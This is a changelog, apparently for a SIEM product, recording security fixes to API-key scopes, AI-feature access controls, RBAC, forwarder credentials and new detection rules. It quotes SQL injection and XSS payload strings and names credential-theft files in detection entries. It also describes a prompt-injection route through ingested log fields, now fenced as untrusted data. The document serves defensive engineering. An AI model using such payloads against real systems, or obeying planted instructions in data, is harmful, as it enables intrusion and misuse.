+- **The release tool would have refused to run.** Its anchor precondition demanded a `> **Latest (` banner, and `main` currently has none — the last two releases were cut by a process that writes the banner without the label, which is also why `parser-count-consistency` was failing there. The insertion point it computes already accepts a demoted versioned banner; the separate precondition was stale. Verified against a clean `origin/main` checkout: the same assertion fails there with none of this release's changes applied.
+
+### Gates
+
+- parser-universe block **3ci**, fifteen assertions. Each fix fails on revert and none crashes. The block pins that a record carrying ESET's own markers is still ESET, and that an action object never reaches the outcome column.
+- Ledger: **205 fixed, 2 open**.
+
+## [2.1105.0] - 2026-08-23
+
+### Security — API-key read scope is now a decision, not a default
+
+- **Every `GET /api/…` route is classified or explicitly baselined.** `keyAllowsReadToPath` allows any path absent from `READ_SENSITIVE_PATH_RULES`; 246 of 533 GET routes were absent. Classified every remaining family whose response discloses operator configuration, detection logic, security posture, threat intelligence, evidence, or an alias of already-gated data. What stays open is 24 routes — liveness probes, the pre-login surface, and endpoints returning only the caller's own session state — each with a written reason. This is the systemic correction the Build 62 report asked for after its three named families.
+- **`tests/read-scope-inventory.test.ts`** walks the registered GET routes and fails on a new unclassified route, on a baseline entry that has since been classified or deleted, on a baseline entry with no reason, and on any advertised `read:` scope that governs nothing. It shares `scripts/routeSourceScan.ts` with the OpenAPI generator, so the gate and the published API reference cannot disagree about what exists.
+- **B62-CODE-008 — `/api/data-export` was still default-allowed.** Webhook destination URLs, the Splunk HEC endpoint/index/sourcetype, and OTLP collector endpoints, readable by any scoped key. Response-level secret redaction was already correct and is unchanged; the destinations now require `read:config` / `manage:config`.
+- **`read:rules` and `read:search` were advertised and enforced nowhere.** `read:rules` mapped no path; a key scoped exactly `read:search` was denied `/api/search`. Both now govern their surfaces. `read:search` is deliberately not accepted on `/api/logs` — running a query is not browsing the raw store.
+- **`/api/soc/…` and `/api/v1/…` collapse to `/api/…` before matching, on both floors.** They are alias mounts of the same `socOperations` router, so a rule written once was escaped by two other spellings. Six aliases were hand-listed across the two floors and the rest were not: `/api/soc/offenses/:id/export` answered any key, and an ingest-only `write:logs` key reached `POST /api/v1/alerts/:id/acknowledge` through the write floor's coarse default. `canonicalScopePath` serves both and cannot be forgotten for a rule added later.
+- `/api/sso-configs` matched neither `/api/sso` nor `/api/sso-config` under the prefix boundary, so the SSO configuration router sat outside the rule written to cover SSO.
+
+### Security — the two board-facing artifacts no longer borrow the platform key
+
+- **New `allowEnvironmentFallback` provider option (default true, so interactive features are unchanged).** 2.1103.0 routed report narration and the security brief through `aiModelProvider`, which fixed the model and task ACLs — but `getFallbackClient` still reached `process.env.ANTHROPIC_API_KEY` when the tenant had no enabled model. That is the audit's own acceptance criterion: *"a tenant with no enabled/assigned approved model receives a deterministic template narrative rather than an environment-provider invocation."* Both artifacts now pass `false` and render the template. A scheduled report has no human principal and `scheduled_reports` records no owner, so this refusal is the only thing confining it. The guard sits on the success path **and** the catch path — an error is not an authorization decision, the same placement bug the model ACL had.
+
+### Truthfulness — a withheld scheduled report is visible
+
+- **`scheduled_reports` gains `last_status`, `last_error`, `last_error_at`** (`ADD COLUMN IF NOT EXISTS`, so an existing deployment picks them up on boot). 2.1103.0 correctly withheld the artifact and the email when a report input failed — but the run is CLAIMED by stamping `last_run_at` before generation (that claim is what stops two replicas firing the same schedule), so the row still read "last run: a moment ago" with nothing delivered. A schedule producing nothing for a month was indistinguishable from one working perfectly, with one log line as the only trace.
+
+### Security — a credential verifier was shipping in unencrypted backups
+
+- **`tenants.forwarderSecretHash` added to `BACKUP_REDACTED_FIELDS`.** Missed when the column was introduced in 2.1102.0; `tests/backup-redaction-gate.test.ts` is wired into CI and had been failing on `main` since. It is a sha256 of the issued forwarder secret, exactly like `api_keys.keyHash`, and is withheld for the same reason. The gate's secret-name heuristic now excludes timestamp columns, so `forwarderSecretSetAt` — a date — is not flagged for containing the word.
+
+### Tests — four gates that pinned an implementation, not a property
+
+Each was rewritten and then shown to still fail on the defect it exists for.
+
+- **`ai-budget-gating`** asserted `isOverBudget` appears before `messages.create` in a source window — i.e. it checked the hand-rolled budget check bolted onto each bypass. It could not notice those same callsites were skipping model enablement, the task assignment and both ACLs (which is how Build 62 found them separately), and would have gone green for a third callsite copying the pattern. It now asserts the property that makes the budget unbypassable: the check lives once in `chat()`, and no module outside the provider layer constructs a model client. The platform-key rule is applied narrowly to the two former bypasses — `aiService`, `logGate`, `realtimePipeline` and `incidentNarrativeEngine` mention a key for different, legitimate reasons, and flagging them would be a false alarm that gets the rule deleted.
+- **Security invariants 166 and 175** required the literal alias strings `/api/soc/iocs`, `/api/v1/offenses`, … to appear in the source — pinning the workaround that left `/api/v1/alerts` uncovered while those two were checked. They now assert the aliases are collapsed before matching, and that the canonical rules exist for the collapse to resolve to.
+- **"Bulk export must NOT be folded into `manage:config`"** asserted a *count* of `scopes: ["export:data"]` occurrences: any unrelated export rule broke it, and a rule that did fold `manage:config` into the backup namespace would have passed as long as the total stayed at two. It now inspects the rules that reach `/api/backups` and `/api/exports`.
+- **`report-export-scope-enforcement`** sliced the download handler with `start + 8000` and asserted the scope check precedes the offenses SELECT. Adding a few comment lines moved `FROM offenses` from ~7,900 to 8,062 and the assertion failed over prose while the order it checks was untouched. It now slices to the end of the handler.
+
+### Refactor
+
+- `scripts/routeSourceScan.ts` extracts the source route scanner and its mount-prefix table from `scripts/generate-openapi.ts`, which now imports it. Verified byte-identical output for both generated artifacts. Two copies of a hand-maintained mount map is how a new sub-router escapes the published docs and the scope gate at once.
+- `classifyReadPath()` answers "which scopes cover this path, or none" — so the inventory can ask whether a route is classified instead of probing with a chosen scope and reading an allow as an absence, which is how an inventory of this list undercounts itself.
+- `/api/files` is the uploaded-evidence index (no content-download route exists), so it sits with the other evidence metadata under `read:offenses`/`read:cases` rather than under `export:data`, which means a full-tenant dump and deliberately implies nothing else.
+
+## [2.1104.0] - 2026-08-22
+
+### Thirteen more prose-chain criticals
+
+The shape work continues. A prose chain is three or more words joined by
+unbounded `.*`, which demands those tokens in that order on one line — 7.3%
+PROVEN against 78.4% for bounded rules. Each of these had never fired:
+
+- **ProxyLogon / ProxyShell** — `autodiscover.json?@` smuggling, the
+  `X-BEResource` SSRF cookie, `Set-OabVirtualDirectory` planting the web shell.
+  The old rule needed IIS to diagnose the request it was serving.
+- **Cobalt Strike named pipes** — Sysmon event 17 writes the pipe name verbatim.
+  The framework's other default names, `ntsvcs` and `scerpc`, are deliberately
+  excluded: those are real Windows RPC pipes on every domain member, and matching
+  them would alert on the operating system doing its job.
+- **Citrix Bleed** — CVE-2023-4966 paired with the appliance name, because the
+  OpenID discovery path exists on plenty of products and is ordinary traffic on
+  its own.
+- **Atom bombing** — `GlobalAddAtom` followed by `NtQueueApcThread`, which is
+  what the technique *is*.
+- **Userland unhooking** — an ntdll `.text` overwrite or a direct syscall stub,
+  not `EDR.*unhook.*detected`.
+- **SAP RFC** — the audit log names the function module, and a short list of them
+  grant code execution or a bulk read of the credential table.
+- Plus **Kerberos RC4 service tickets**, **POS RAM scraping**, **password
+  manager vaults**, **QakBot via OneNote**, **crypto wallet theft**, **Outlook
+  attachment execution**, and **historian tampering**.
+
+### What the decoys found
+
+- **The SAP rule fired on an ordinary batch job.** A first draft matched any AU5
+  audit record mentioning an RFC call — and a healthy SAP system makes RFC calls
+  continuously, so the message class says nothing by itself. The named modules
+  were always the point; the branch went.
+- **"Email Attachment Executed After Receipt" fired on WINWORD.EXE.** It asked
+  for an execution word and an executable extension somewhere on the line, and
+  Word opening a `.docx` out of the Outlook cache satisfied both — the launching
+  binary's own name ends in `.exe`. The dangerous extension must follow the
+  CACHE PATH, and a `[^\n"]` guard stops the match crossing the closing quote
+  into an unrelated token.
+
+### Three overlaps this batch introduced against rules that already existed
+
+Caught by the multiplicity bench, not by reading anything:
+
+| overlap | resolution |
+| --- | --- |
+| A second Cobalt Strike pipe rule in another pack, firing together on 6/6 shared events | Retired into the rewritten rule, folding in the `mojo_7###` branch it had |
+| Golden/silver ticket names duplicated from "Golden Ticket Attack Detected" | Removed. That rule owns forgery evidence — `kerberos::golden`, Rubeus, 4768 with RC4, absurd lifetimes. What is left here is the one thing it does not read: a SERVICE ticket (4769) issued with RC4 in an AES domain |
+| Browser credential stores claimed by the password-manager rule | Removed. `logins.json`, `key4.db` and Chromium's "Login Data" belong to "Browser Credential Theft", which reads them alongside the browser name. A browser is not a password manager and the remediation differs — one is a profile reset, the other is a master password and every secret behind it |
+
+The third fix exposed a scenario that would then have gone uncovered: the stealer
+line named no browser, so it was corrected to carry the full Chrome profile path
+an EDR actually logs.
+
+### Gates
+
+**efficacy 702/702** (floor 636) · **false positives 0.00%** · **multiplicity
+1.44** with detected coverage 630 → 655 · every shipped rule reachable · no rule
+fires on the state it protects · no rule needs a verdict word on every branch ·
+security regression **3,100** · repo-integrity 14 · README claims 21 · tsc clean.
+
+PROVEN 499 → 512, UNTESTED 1,034 → 1,020, **critical UNTESTED 255 → 241**.
+Prose-chain ratchet 1,007 → 993.
+
+## [2.1103.0] - 2026-08-22
+
+### Security
+
+- **An unreadable role table restored the built-in admin permission set.**
+  `resolvePermissions` caught every database error in an empty `catch {}` and
+  fell through to `BUILTIN_PERMISSIONS[roleName]`, defended as "fail-safe, not
+  fail-open: the built-in set is the same privilege the hierarchy would have
+  granted". It is not the same privilege — `BUILTIN_PERMISSIONS.admin` carries
+  `backups:*` and `agents:*` and **neither seeder grants them** — so on a stock
+  install a role-table blip handed an admin two families their persisted row
+  never contained, and cached it for 30s. Resolution is now three-state
+  (`resolved` / `builtin` / `unavailable`) modelled on `server/aiAclState.ts`;
+  `unavailable` denies and is never cached; `requirePermission` answers **503**
+  for it, keeping 403 for a genuine denial. `server/rbac.ts`
+
+- **Two AI features bypassed model and task ACLs.** The executive report
+  narrative and `GET /api/security-brief` each constructed an Anthropic client
+  from `process.env.ANTHROPIC_API_KEY` on a hard-coded model. A tenant token
+  budget was the only gate, and a budget is not an authorization control. The
+  brief never read `req.user`, so per-user grants could not apply even in
+  principle. Both now resolve through `aiModelProvider.chat` under the existing
+  `report_generation` task type, carrying the initiating user; a denial falls
+  back to the deterministic template. `server/reportGenerator.ts`,
+  `server/routes.ts`
+
+- **Two unmapped API-key read namespaces.** `keyAllowsReadToPath` default-allows
+  any GET outside its rule table, and both the endpoint-agent fleet and
+  `/api/security-brief` were outside it — so a key scoped `read:logs` inherited
+  its owner's fleet inventory (per-host OS and agent versions, heartbeat
+  liveness, cloud metadata, `certificateFingerprint` / `authMethod`) and could
+  invoke the brief's model. A new `read:agents` scope covers `/api/agents`,
+  `/api/agent-groups`, `/api/agent-detection-rules`, `/api/agent-version` and
+  `/api/fleet`; the brief requires `read:analytics` or `manage:reports`. The
+  credential-minting `GET /api/agents/:id/installer` is deliberately **not**
+  widened — it stays `manage:config` only. `server/apiKeyService.ts`
+
+- **The security brief sent ingested log categories to the model unfenced.**
+  `POST /api/logs/ingest` is not behind `isAuthenticated` (remote agents carry no
+  cookie) and `category` is unvalidated free text, so an agent token or a
+  `write:logs` key could plant instruction-shaped text that landed inside the
+  instruction sentence. Now clamped, bounded, JSON-serialized and fenced in
+  `<UNTRUSTED_DATA>` — reusing `clampPromptField` from `reportGenerator`, which
+  had already been fixed for exactly this. `period` is also constrained to the
+  three windows the route implements rather than taken raw from the query string.
+
+### Fixed
+
+- **Executive PDF reports fabricated a healthy posture after a telemetry
+  failure.** Every zero fallback in `collectMetrics` is replaced by a typed
+  `ReportDataUnavailable` naming the failed input — including three inner catches
+  that swallowed at `debug` and produced a *mixed* report of real alert counts
+  beside a fabricated "0 detection rules active". The three report routes answer
+  **503**; the throw precedes `reportCache.set` and `reportHistory.unshift`, so
+  nothing fabricated is cached or recorded; the scheduler withholds the artifact
+  and the email and logs `WITHHELD` instead of `completed`.
+  `server/reportGenerator.ts`, `server/routes.ts`, `server/reportScheduler.ts`
+
+### Changed
+
+- **`tests/ai-budget-gating.test.ts` now asserts the property, not the shape.**
+  It searched for `messages.create`, anchored on the literal model id
+  `claude-haiku-4-5-20251001`, and closed with "Both platform-key AI callsites
+  now respect the tenant budget" — encoding the bypass as the intended design. It
+  therefore passed throughout the period both routes bypassed every AI ACL, and
+  would have gone red the moment they were fixed. Second time in two releases a
+  gate broke because it pinned an implementation instead of an invariant.
+
+### Added
+
+- `tests/rbac-fails-closed.test.ts`, `tests/report-and-brief-governance.test.ts`,
+  `tests/api-key-agent-fleet-scope.test.ts` — all CI-wired, each shown to fail on
+  the reintroduced defect. The fleet gate reads route mounts out of `server/` and
+  asks the real matcher, so a namespace added later cannot inherit the lenient
+  default the way these two did.
+- `docs/BUILD62_AUDIT_RECORD.md` — the evidence, the premise correction on the
+  RBAC finding, and the two deliberate non-changes.
+
+### Notes
+
+- The audit modified no source and shipped no patch. Its five probes were adapted
+  and run against this tree before and after: fleet reads went 12/12 allowed →
+  12/12 denied, the brief `read:logs`/`read:alerts`/`use:ai`/`read:ai` → all
+  denied, the RBAC outage `{integrationsDelete, usersDelete, aiUse}` all true →
+  all false, and the report probe stopped producing a PDF at all.
+- **A `read:logs`-scoped key polling `/api/agents` or `/api/security-brief` will
+  now receive 403.** Sessions, unrestricted keys and `admin`-scoped keys are
+  unaffected. This is a deliberate tightening, the same trade accepted when the
+  AI read floor was closed in 2.1101.0.
+
+## [2.1102.0] - 2026-08-22
+
+### The gaps left open after 2.1100.0
+
+2.1100.0 closed seventeen of eighteen Build 61 findings and left three things undone, alongside a set of operational recommendations from both audits. This closes all of them.
+
+**F-003 — the legacy forwarder credential lived in the URL path**
+- `server/forwarderAuth.ts` (new) — `POST /api/bindplane/logs/:agentId` and `/api/fluentbit/logs/:agentId` authenticated by validating that the path segment looked like a UUID and looking up the tenant that owned it. That was the whole check: no header secret, no HMAC, no nonce, no mTLS, nothing hashed at rest. Every tenant read returned the value and the UI rendered it copyable, so anyone who could read tenant metadata held a credential that submits forged events into that tenant's evidence store.
+- Guessing was never the threat. A credential in a URL PATH is recorded by every reverse proxy and load balancer that sees the request, kept in browser history, captured in screenshots and support bundles, and pasted into tickets. Disclosure and replay needed no cleverness.
+- The agent ID stays as a non-secret IDENTIFIER; the credential moves to `X-API-Key` or `Authorization: Bearer`, stored as sha256 and compared with `timingSafeEqual`. Generated once at `POST /api/tenants/:id/forwarder-secret` (admin, audited) and never retrievable — no GET route can return it, and the hash is stripped from every tenant response at every role, replaced by a `forwarderSecretConfigured` boolean.
+- **The deprecation window is the load-bearing part.** Requiring the header immediately would break every deployed forwarder the moment an operator upgraded — silently, on the one component whose job is not to lose events. A tenant with NO secret still ingests on the identifier alone and logs a deprecation warning hourly; setting a secret makes it mandatory for that tenant from the next request, with no fallback once one exists; `EXSIEM_REQUIRE_FORWARDER_SECRET=true` closes the window fleet-wide.
+- Verified on a booted server against PostgreSQL: 401 with no header, 403 with a wrong secret, 201 with the correct one, and 201 plus the warning while unset.
+
+**F-011 — registration order was an unchecked correctness dependency**
+- `server/routes.ts` — `setupSecurity(app)` is commented "must be first" and was registered after TWENTY-THREE direct routes. Express walks the stack in registration order, so the ClickHouse admin pair, audit seal/verify, `/api/logs/reparse`, the maintenance-alert surface and the TLS certificate install endpoint all answered without helmet, without CORS, without the TRACE/TRACK block and outside the global limiter. They carry their own `isAuthenticated`/`requireAdmin`, so this was not an auth hole — it was every other layer silently not applying, to the most sensitive handlers in the file, decided by where in 22,800 lines a handler happened to be typed.
+- Moved above them. Only the nine probe routes now precede it, and that exception is an explicit tested list rather than a property of line numbers.
+- `tests/route-manifest.test.ts` (new) — reads the manifest from source and asserts: nothing but the declared probes precedes `setupSecurity`; no literal path is shadowed by a parameterized sibling registered earlier; no duplicate `(method, path)`; no route names the generic limiter twice. The shadow check tolerates the two places the codebase already defends deliberately (`/api/reports/:id` falls through with `next()` for `"history"`; `/api/tenants/:id` serves `"current"` itself) and was verified to catch a planted shadow — it did not, on its first attempt, and the reason was a bug in its own escape order that made it compare zero pairs while reporting success.
+- The audit's other recommendation — splitting the route surface into domain routers — is not done. A 22,800-line refactor carries more risk than the defects it would prevent, and it is not what makes the order safe; a checked invariant is. This gate keeps holding if the split happens later.
+
+**Deployment prerequisites (both audits, operational follow-up)**
+- `server/storageTieringEngine.ts` — `coldStorageStartupPreflight()` gives the cold-tier directory the boot check the backup directory already had: exists or is creatable, write-probed (a create that succeeds is not a write that succeeds), not world-accessible, owned by the running uid. Its default `/var/lib/exsiem/cold` is not created for the service user by a from-source install, so an unusable path otherwise surfaced as `EACCES` inside a scheduled lifecycle run days after go-live. Warns loudly, never blocks startup.
+- `.github/workflows/ci.yml` — `container-install-smoke` builds both Dockerfiles from a clean checkout, brings up the documented Compose stack on an empty volume, asserts the migrate service exits 0 and the app becomes healthy, and checks both production images carry `VERSION`. `tests/container-artifact-completeness.test.ts` catches the F-001 class statically and cheaply; this catches a build that fails for any other reason. **Not verified locally** — Docker Hub's blob CDN is blocked from this environment, so the job has never run.
+- `packaging-root` — a container lane (root) for `deb-postinst-failure-semantics`, which needs to create `/opt/exsiem-agent`. An audit classified its failure as a sandbox permission gap, correctly, which also means it was proving nothing where it ran. The lane asserts it really is privileged first.
+- `multinode-sized` — the multi-node tests run on `workflow_dispatch` rather than every push. They document instability below four cores and both timed out in an audit's constrained sandbox; wiring them into every PR would manufacture that ambiguity continuously, and a flaky required check gets ignored and then deleted.
+
+**The three "brittle test" classifications were all correct**
+- `tests/backup-truncation-surfacing.test.ts` pinned a literal `action: "backup_created"` while the route selects the action dynamically (`status === 'completed' ? … : "backup_failed"`), so it failed on code that records `truncated` correctly. Now asserts the property; verified to still fail when the flag is removed from the audit event.
+- `tests/b47-tenant-scoped-fetch.test.ts` flagged `client/src/pages/mobile-install.tsx`, whose reachability probe is deliberately cross-origin and `credentials: "omit"` — attaching tenant headers would disclose session context to an operator-supplied external address, the opposite of what the gate protects. The exemption is now EARNED (the call must declare `credentials:"omit"` and target an interpolated origin) rather than listed by filename, so a same-origin call cannot claim it — verified.
+- `tests/parser-drops-detection-subject.test.ts` asserted Wazuh ingest was absent after it had been deliberately re-added, and failed for that wrong reason. The right one was true underneath: the parser bound `const d = obj.data ?? {}` and read only `d.*`, while `syscheck` is a top-level key — so a `/etc/passwd` integrity alert normalized without the path, and every shipped `/etc/passwd`, `/etc/shadow` and `/etc/sudoers` rule was inert on the most-used module of that stack. A stale assertion did not merely fail to catch a defect; it occupied the place where the check for it belonged.
+
+**Wazuh/OSSEC ingest removed, and the removal finished**
+- Per the product owner: Wazuh agents will never talk to ExSIEM, which has its own agents. Both remediations existed (this branch fixed the parser, main removed the support); the removal wins.
+- `server/detectionCoverage.ts` — the removal was complete for INGEST and not for the CLAIM. `SOURCE_PATTERNS` maps a configured source NAME to the telemetry classes a coverage report treats as present, and still listed `wazuh|ossec` under endpoint + process + file + registry — so a source someone named "wazuh" would flip BLIND ATT&CK techniques to COVERED off its name alone, for telemetry no parser can read. It now falls through to `unclassifiedSources`, which downgrades those verdicts to `probable`. Pinned beside the absence assertion with a control that the endpoint pattern still classifies the agents ExSIEM does ingest.
+- Deliberately kept, because they concern other products' agents on a monitored host rather than ingest: `agent/exsiem-ktelemetry.js`'s `SECURITY_TOOL_COMMS` (killing a co-installed Wazuh agent is defense evasion, T1562.001, and ExSIEM's own agent should still see it) and the tamper/stop rules in packs 01, 04 and 05, which match those names in message text from any source.
+
+**Gates**
+- New: `tests/forwarder-credential.test.ts` (34), `tests/route-manifest.test.ts` (17). Both verified to fail on reverting any file they cover.
+- Repaired: `backup-truncation-surfacing`, `b47-tenant-scoped-fetch`, `parser-drops-detection-subject` — each shown to still catch its real defect after the repair.
+- 446 CI gates green; 3,100 security-regression invariants hold; `tsc` clean.
+
+## [2.1101.0] - 2026-08-22
+
+### Security
+
+- **`/api/ai-analyst` was outside the API-key AI read floor.** `GET
+  /api/ai-analyst/actions` returns `getAvailableActions()` — the catalogue of
+  agentic actions the AI analyst may take — and fell through to
+  `keyAllowsReadToPath`'s lenient default, because `/api/ai-analyst` does not
+  prefix-match `/api/ai` under the `pre` / `pre + "/"` boundary. A key scoped
+  `["read:logs"]` could read it. Found by writing the new gate to read route
+  mounts out of `server/` instead of pinning a hand-listed set of paths.
+  `server/apiKeyService.ts`
+
+### Fixed
+
+- **Wazuh FIM alerts dropped the file they were about, making four detection
+  rules inert.** `parseWazuhAlertJson` bound `const d = obj.data ?? {}` and read
+  only `d.*`, but `syscheck` is a top-level key on a Wazuh alert. The parser
+  recognised `syscheck` in `rule.groups`, labelled the record `file_integrity`,
+  and emitted nothing naming the file. Detection conditions resolve
+  `log.message`, so every `/etc/passwd` rule was unmatched against Wazuh ingest.
+  Wazuh/OSSEC support is **removed** — the parser, its dispatch in
+  `server/logParsers.ts`, and its `parser-universe` coverage. Headline parser
+  counts drop 3,880 → 3,879 in `README.md`, `docs/SUPPORTED_LOG_SOURCES.md` and
+  `docs/DESIGN-PARTNERS.md`.
+
+- **`b47-tenant-scoped-fetch` was red on `client/src/pages/mobile-install.tsx`.**
+  That fetch is a deliberate cross-origin reachability probe against the address
+  an operator typed for their phone, carrying `mode: "no-cors", credentials:
+  "omit"` so no session cookie or tenant header leaves for a third-party host —
+  the same reason `federated-search.tsx` is already exempt. Now a listed
+  exception whose probe pins both properties, so it cannot quietly become a
+  credentialed call.
+
+### Added
+
+- **`tests/api-key-ai-read-scope.test.ts`** — the AI read floor landed in
+  2.1100.0 with nothing exercising it. Asserts `read:logs` and `use:ai` are
+  denied every AI configuration path (invoking AI is not reading how AI is
+  configured), that `read:ai`/`manage:ai` are allowed, and that **every**
+  `/api/ai*` route mounted in `server/` is covered — ground truth rather than a
+  pinned list. CI-wired.
+
+- **A functional ACL rollback assertion** in `tests/ai-model-acl.test.ts`. The
+  existing gate checked only that `db.transaction(...)` wraps the DELETE and
+  INSERTs, which cannot tell a real transaction from one whose statements
+  escaped it. It now fails a replacement for real and asserts the prior
+  restriction survives — the case that used to widen a user's authorization
+  while returning an error.
+
+- **`docs/BUILD61_AUDIT_RECORD.md`** — why the supplied patch was not applied
+  (the gate it breaks, the imports that fail, the fallback it removes), and the
+  parser claim recorded as not reproducing with the evidence.
+
+### Notes
+
+- The supplied patch was **not applied**. All seven of its findings were already
+  fixed in `f7c2263` (2.1100.0), in a stronger form: a three-state `AclState`
+  denying at four model-selection sites, rather than a thrown error a caller can
+  swallow.
+- Full suite re-run against a live Postgres 16 instance with `npm run build`
+  done first: **672 passed, 1 failed** (1379s). The one failure,
+  `backup-truncation-surfacing`, is pre-existing and unrelated — it fails
+  identically on `edfb634`, the commit before this one, and nothing here touches
+  `server/backupService.ts`. Left open rather than papered over.
+- The audit classified `deb-postinst-failure-semantics`,
+  `multinode-connection-exhaustion` and `ingest-node-live-acceptance` as
+  root-required or resource-constrained environment failures. All three **pass**
+  here (0.7s / 23.9s / 85.4s), so that classification did not hold — the
+  constraint was their runner, not the code.
+
+## [2.1100.0] - 2026-08-22
+
+### Build 61 audits — AI authorization, container packaging, and a SIEM that could not search for attacks
+
+Two independent audits of 2.1097.0: a codebase audit (B61-CODE-001…007) and a full static scan (F-001…F-011). Seventeen of eighteen findings reproduced against source; one did not reproduce as stated and is recorded below with what was actually wrong.
+
+**P0 — AI authorization fails closed (B61-CODE-003/004/005/007)**
+- `server/aiAclState.ts` (new) — an explicit `unrestricted | restricted | unavailable` state. `getAllowedModelIds()`/`getAllowedTaskTypes()` returned `Set | null` for BOTH "no rows, therefore unrestricted" and "the query threw", and every consumer read the shared value as unrestricted. A user confined to one approved model gained the tenant model set during an ACL-table error; a user confined to `log_search` could invoke any task.
+- `server/aiModelProvider.ts` — the ACL is resolved BEFORE the `try` in `getFallbackClient` and honoured in the `catch`. The existing `if (allowed) return null` guard was correct and correctly placed, but `storage.getAiModels()` throws from inside the same try one line above where the ACL was read, and the catch returned the process-level `ANTHROPIC_API_KEY` client unconditionally — so an error, not a decision, promoted a restricted request to the platform key. All four model-selection sites (task assignment, fallback, escalation chain, tier router) now deny on `unavailable`.
+- `server/aiModelAcl.ts`, `server/aiTaskAcl.ts` — `setUserModelAccess`/`setUserTaskAccess` run delete-then-insert in one transaction. They were separate autocommitted statements over a model where no rows means unrestricted, so an insert failing after the delete committed did not merely fail the request — it removed the restriction being replaced. Management reads now throw rather than returning an empty array, which is how this product spells "unrestricted".
+- `tests/security-regression.test.ts` — invariant 725 exists to prevent this exact bypass and missed it, because it inspected only the success path. Now requires the denial on both paths, checks the property rather than the old expression's spelling, and requires the ACL to be resolved outside the try. Verified to go red when the catch-path guard is removed.
+
+**Critical — the documented container install path could not build (F-001)**
+- `deploy/Dockerfile` — the builder stage never copied `tools/`, and then ran `npm run build` (prebuild = `tools/fetch-world-atlas.cjs`) — MODULE_NOT_FOUND before Vite. The same stage is what `deploy/docker-compose.yml` builds for its mandatory `migrate` service (`node tools/db-push.cjs --force`), which the app waits on. `tools/` is now in both stages, so `entrypoint.sh`'s preferred migrator exists rather than depending on an opportunistic `npm install drizzle-kit` whose failure is swallowed at image build.
+- `Dockerfile` — the root production stage omitted `VERSION`, so `/api/health` reported its hard-coded `2.0.0` fallback while `updateService` and AI-agent provenance reported `unknown` (F-009).
+- `tests/container-artifact-completeness.test.ts` (new) — parses each stage's COPYs and resolves what that stage runs (npm lifecycle scripts, compose `command:` arrays, the entrypoint's own references), then asserts every referenced repo file is present. Existing container checks read the compose file, which references both missing files perfectly happily.
+
+**High — a SIEM that rejected and rewrote its own evidence (F-006)**
+- `server/securityHardening.ts` — `detectSQLInjection` no longer blocks by default. It ran globally, before every route, and answered 400 to any request carrying a SQLi signature. Measured on the real middleware: `UNION SELECT password FROM users`, `' OR 1=1--`, `xp_cmdshell` and `/* … */ DROP` were all refused, and `POST /api/siem/detection-rules/test-match` could not be given a SQLi log line to test a SQLi rule against. Detection is kept as telemetry (recorded on the request, logged); `EXSIEM_BLOCK_SQLI_PATTERNS=true` restores rejection for a deployment fronting something that is not parameterized. ExSIEM's own database access is parameterized throughout — the `sql.raw` uses are DDL over internal constants and validated identifiers, with no request-derived value among them.
+- `server/security.ts` — `validateInput` no longer strips `< > " ' &` from every query parameter, and the cap is 8 KB rather than 1,000 characters. `<script>alert(1)</script>` became `scriptalert(1)/script`, `O'Brien` became `OBrien` and `&` was deleted from every URL under investigation — silently, so the analyst was shown results for a query they had not written. Query values are also no longer trimmed: leading and trailing whitespace is data in a log line.
+
+**High — traffic correctness (F-004, F-005)**
+- `server/security.ts` — `apiLimiter` counts once per request. It is mounted globally AND named on 486 of 518 direct route registrations; same instance, same store, and session is installed before `registerRoutes` so both derive the same key. Measured: one request consumed two units of a 500-per-15-minute budget. Fixed at the limiter rather than by editing 486 call sites, whose failure mode would be silently unlimiting a route.
+- `server/index.ts` — body-size policy is keyed by the limit each protocol declares. A route-level parser cannot raise a limit the global parser already applied, so `/api/fluentbit` (declares 10mb), `/v1/logs` and `/api/v1/logs` (declare 16mb — the paths the docs give exporters) all received 1mb, and `/api/otlp/v1/logs` received 10mb against its declared 16.
+
+**High — SSRF policy (F-002) and its inconsistencies (F-008)**
+- `server/lib/ssrfGuard.ts` — `EXSIEM_ALLOW_PRIVATE_INTEGRATION_URLS` permits RFC1918/loopback and never metadata. It used to `return true` before any check, so enabling it for an on-prem Splunk also accepted `169.254.169.254` and the per-cloud metadata hostnames; `safeFetchJson` separately dropped the connect-time resolver under the same flag, removing the DNS-rebinding control from precisely the deployments that had widened the policy. `guardedLookupMetadataOnly` and `isMetadataHost` already existed for the object-store path and are now used here. Measured: three metadata endpoints allowed before, blocked after, with both intended RFC1918 targets still reachable.
+- One shared `privateOutboundAllowed()` policy is read at create, edit, test and run time. `WEBHOOK_ALLOW_PRIVATE` let a private webhook be saved while send time called a public-only check that ignored the flag (saved, never delivered); the EDR flag was honoured at poll time but not by create/update/test (the documented switch could not get a collector configured). `WEBHOOK_ALLOW_PRIVATE` is kept as an alias.
+
+**High/P1 — reporting integrity (B61-CODE-002) and scope enforcement (B61-CODE-006)**
+- `server/executiveRiskRoutes.ts` — alert counts, log volume and detection coverage propagate a typed `RiskDataUnavailable` instead of leaving pre-initialised zeros behind a catch. Fault-injected against live Postgres by renaming each table: an unreadable `alerts` table returned **200, grade A, risk score 0** with a matching board briefing; it now returns 503 naming the input, with no grade, score, probability or cost, and says outright that this is not a low-risk result. The weekly trend no longer synthesises a week of history from the current score. The client renders the state rather than a generic failure.
+- `server/apiKeyService.ts` — `READ_SENSITIVE_PATH_RULES` covers the AI configuration surface. `read:ai` is advertised in the key UI and the WRITE floor already confined these paths to `manage:ai`, but the read floor never listed them, so a `read:logs` key inherited its owner's access to model endpoints, task routing and system prompts, token budgets, per-user grants and agent policy. `use:ai` is deliberately not accepted — it means invoke, not read configuration.
+
+**Medium — provisioning and coverage honesty (F-010, F-007)**
+- `server/routes.ts` — tenant creation awaits the required baselines (RBAC roles, storage config) and returns `provisioning: { ready, failed, pending }`. All five seeds were fire-and-forget behind a `.catch` that logged a warning, then 201 — so a transient error left a tenant the API had called a success with no roles, which in MSSP automation is the next request.
+- F-007 does NOT reproduce as stated. The six seeded `detection_rules` cannot auto-create false-positive offenses, because nothing evaluates that table against logs: the realtime pipeline compiles `correlation_rules`, endpoint pre-detection uses `agent_detection_rules`, and the only other reader is a stateless `test-match`. What IS wrong is adjacent and worse: those rules ship enabled with severities and an `autoCreateOffense` flag nothing honours, and `server/zeroTrustEngine.ts` and `server/reportGenerator.ts` counted them as detection coverage — so a brand-new tenant scored six rules of Zero Trust posture, and a compliance report stated six active detection rules, from content that has never examined an event. Both now count `correlation_rules`. The rule logic is retuned regardless, because it is what an operator reads and copies: `message contains "SELECT"` at High becomes SQLi attack syntax, five events merely categorised `auth` become five authentication FAILURES grouped by source IP, and `contains "sudo"` becomes sudo failure and abuse.
